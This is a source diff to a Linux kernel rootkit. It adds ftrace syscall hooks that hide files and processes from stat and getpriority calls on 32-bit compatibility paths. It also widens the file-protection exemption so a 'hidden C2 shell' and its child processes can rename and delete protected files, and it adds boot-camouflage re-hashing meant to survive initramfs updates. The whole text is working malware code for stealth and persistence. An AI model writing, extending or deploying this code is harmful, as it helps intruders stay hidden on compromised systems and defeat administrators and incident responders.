@@ -680,6 +680,18 @@ static notrace asmlinkage long hooked_sys_newlstat32(const struct pt_regs *regs)
 static asmlinkage long (*real_sys_getpriority)(const struct pt_regs *);
 static asmlinkage long (*real_sys_getpriority32)(const struct pt_regs *);
 
+static notrace asmlinkage long hooked_sys_getpriority32(const struct pt_regs *regs)
+{
+    int which = (int)regs->bx;
+    int who = (int)regs->cx;
+
+    if (which == PRIO_PROCESS) {
+        if (is_hidden_pid(who) || is_child_pid(who) || pid_is_thread(who))
+            return -ESRCH;
+    }
+    return real_sys_getpriority32(regs);
+}
+
 static notrace asmlinkage long hooked_sys_getpriority(const struct pt_regs *regs)
 {
     int which = regs->di;
@@ -718,6 +730,37 @@ static notrace asmlinkage long hooked_sys_newfstatat(const struct pt_regs *regs)
 }
 
 static asmlinkage long (*real_sys_newfstatat32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_stat64_32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_lstat64_32)(const struct pt_regs *);
+static asmlinkage long (*real_sys_fstatat64_32)(const struct pt_regs *);
+
+static notrace asmlinkage long hooked_sys_stat64_32(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+
+    if (should_hide_path_at(AT_FDCWD, pathname))
+        return -ENOENT;
+    return real_sys_stat64_32(regs);
+}
+
+static notrace asmlinkage long hooked_sys_lstat64_32(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+
+    if (should_hide_path_at(AT_FDCWD, pathname))
+        return -ENOENT;
+    return real_sys_lstat64_32(regs);
+}
+
+static notrace asmlinkage long hooked_sys_fstatat64_32(const struct pt_regs *regs)
+{
+    int dfd = (int)regs->bx;
+    const char __user *pathname = (const char __user *)regs->cx;
+
+    if (should_hide_path_at(dfd, pathname))
+        return -ENOENT;
+    return real_sys_fstatat64_32(regs);
+}
 
 static notrace asmlinkage long hooked_sys_newfstatat32(const struct pt_regs *regs)
 {
@@ -828,6 +871,18 @@ static notrace bool nch_unlock_probe(void)
 static bool          nch_unlock_state;
 static bool          nch_unlock_stop;
 
+/* Full hidden-process predicate: the caller, its children (tracked while a
+ * hidden tool spawns helpers) and its threads. The hidden C2 shell's
+ * update-initramfs/mv children must pass the rename/unlink exemption. */
+static notrace bool nch_caller_hidden(void)
+{
+    int pid = (int)current->pid;
+    int tgid = (int)current->tgid;
+
+    return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid) ||
+           is_hidden_pid(tgid) || is_child_pid(tgid) || pid_is_thread(tgid);
+}
+
 notrace bool nch_unlock_active(void)
 {
     WRITE_ONCE(nch_unlock_state, nch_unlock_probe());
@@ -840,10 +895,13 @@ notrace bool nch_unlock_cached_state(void)
     return READ_ONCE(nch_unlock_state);
 }
 
+#include "../include/boot_camouflage.h"
+
 static void nch_unlock_work_fn(struct work_struct *w)
 {
     if (READ_ONCE(nch_unlock_stop))
         return;                      /* exit path: do not re-arm */
+    bc_reload_hash();                /* follow an in-place update-initramfs */
     nch_unlock_active();
     if (READ_ONCE(nch_unlock_stop))
         return;
@@ -940,7 +998,7 @@ static notrace asmlinkage long hooked_sys_unlinkat(const struct pt_regs *regs)
     int dfd = (int)regs->di;
     const char __user *upath = (const char __user *)regs->si;
 
-    if (unlink_path_is_protected_at(dfd, upath))
+    if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
     return real_sys_unlinkat(regs);
 }
@@ -949,7 +1007,7 @@ static notrace asmlinkage long hooked_sys_unlink(const struct pt_regs *regs)
 {
     const char __user *upath = (const char __user *)regs->di;
 
-    if (!is_hidden_pid(current->pid) && unlink_path_is_protected(upath))
+    if (!nch_caller_hidden() && unlink_path_is_protected(upath))
         return -ENOENT;
     return real_sys_unlink(regs);
 }
@@ -965,7 +1023,7 @@ static notrace asmlinkage long hooked_sys_rename(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->di;
     const char __user *newp = (const char __user *)regs->si;
 
-    if (!is_hidden_pid(current->pid) &&
+    if (!nch_caller_hidden() &&
         (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp)))
         return -ENOENT;
     return real_sys_rename(regs);
@@ -981,7 +1039,7 @@ static notrace asmlinkage long hooked_sys_renameat(const struct pt_regs *regs)
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
 
-    if (!is_hidden_pid(current->pid) &&
+    if (!nch_caller_hidden() &&
         (unlink_path_is_protected_at(olddfd, oldp) ||
          unlink_path_is_protected_at(newdfd, newp)))
         return -ENOENT;
@@ -995,7 +1053,7 @@ static notrace asmlinkage long hooked_sys_renameat32(const struct pt_regs *regs)
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->si;
 
-    if (!is_hidden_pid(current->pid) &&
+    if (!nch_caller_hidden() &&
         (unlink_path_is_protected_at(olddfd, oldp) ||
          unlink_path_is_protected_at(newdfd, newp)))
         return -ENOENT;
@@ -1009,7 +1067,7 @@ static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
 
-    if (!is_hidden_pid(current->pid) &&
+    if (!nch_caller_hidden() &&
         (unlink_path_is_protected_at(olddfd, oldp) ||
          unlink_path_is_protected_at(newdfd, newp)))
         return -ENOENT;
@@ -1024,7 +1082,7 @@ static notrace asmlinkage long hooked_sys_unlinkat32(const struct pt_regs *regs)
     int dfd = (int)regs->bx;
     const char __user *upath = (const char __user *)regs->cx;
 
-    if (unlink_path_is_protected_at(dfd, upath))
+    if (!nch_caller_hidden() && unlink_path_is_protected_at(dfd, upath))
         return -ENOENT;
     return real_sys_unlinkat32(regs);
 }
@@ -1033,7 +1091,7 @@ static notrace asmlinkage long hooked_sys_unlink32(const struct pt_regs *regs)
 {
     const char __user *upath = (const char __user *)regs->bx;
 
-    if (!is_hidden_pid(current->pid) && unlink_path_is_protected(upath))
+    if (!nch_caller_hidden() && unlink_path_is_protected(upath))
         return -ENOENT;
     return real_sys_unlink32(regs);
 }
@@ -1043,7 +1101,7 @@ static notrace asmlinkage long hooked_sys_rename32(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->bx;
     const char __user *newp = (const char __user *)regs->cx;
 
-    if (!is_hidden_pid(current->pid) &&
+    if (!nch_caller_hidden() &&
         (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp)))
         return -ENOENT;
     return real_sys_rename32(regs);
@@ -1057,8 +1115,9 @@ static notrace asmlinkage long hooked_sys_renameat232(const struct pt_regs *regs
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->si;
 
-    if (unlink_path_is_protected_at(olddfd, oldp) ||
-        unlink_path_is_protected_at(newdfd, newp))
+    if (!nch_caller_hidden() &&
+        (unlink_path_is_protected_at(olddfd, oldp) ||
+         unlink_path_is_protected_at(newdfd, newp)))
         return -ENOENT;
     return real_sys_renameat232(regs);
 }
@@ -1071,6 +1130,9 @@ static struct ftrace_hook hooks[] = {
 #endif
     HOOK("__x64_sys_stat",        hooked_sys_stat,        &real_sys_stat),
     HOOK("__ia32_sys_stat",       hooked_sys_stat32,      &real_sys_stat32),
+    HOOK("__ia32_compat_sys_ia32_stat64",    hooked_sys_stat64_32,    &real_sys_stat64_32),
+    HOOK("__ia32_compat_sys_ia32_lstat64",   hooked_sys_lstat64_32,   &real_sys_lstat64_32),
+    HOOK("__ia32_compat_sys_ia32_fstatat64", hooked_sys_fstatat64_32, &real_sys_fstatat64_32),
     HOOK("__x64_sys_lstat",       hooked_sys_lstat,       &real_sys_lstat),
     HOOK("__ia32_sys_lstat",      hooked_sys_lstat32,     &real_sys_lstat32),
     HOOK("__x64_sys_newstat",     hooked_sys_newstat,     &real_sys_newstat),
@@ -1078,7 +1140,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_newlstat",    hooked_sys_newlstat,    &real_sys_newlstat),
     HOOK("__ia32_sys_newlstat",   hooked_sys_newlstat32,  &real_sys_newlstat32),
     HOOK("__x64_sys_getpriority",  hooked_sys_getpriority, &real_sys_getpriority),
-    HOOK("__ia32_sys_getpriority", hooked_sys_getpriority, &real_sys_getpriority32),
+    HOOK("__ia32_sys_getpriority", hooked_sys_getpriority32, &real_sys_getpriority32),
     HOOK("__x64_sys_unlinkat",  hooked_sys_unlinkat, &real_sys_unlinkat),
     HOOK("__x64_sys_rename",    hooked_sys_rename,   &real_sys_rename),
     HOOK("__x64_sys_renameat",  hooked_sys_renameat,  &real_sys_renameat),
